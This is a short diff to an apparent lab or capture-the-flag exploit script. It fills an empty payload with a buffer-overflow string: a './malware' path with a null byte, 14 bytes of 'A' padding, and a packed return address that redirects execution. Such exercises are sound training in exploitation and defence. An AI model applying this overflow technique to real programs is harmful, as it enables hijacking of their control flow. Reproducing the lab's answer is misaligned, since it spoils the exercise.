@@ -4,7 +4,11 @@
 TODO: replace the empty payload with the bytes required by the lab.
 """
 import sys
+from struct import pack
 
-payload = b""
+payload  = b"./malware\x00"
+payload += b"A" * 14
+payload += pack("<Q", 0x401a6b)
+payload += b"\n"
 
 sys.stdout.buffer.write(payload)
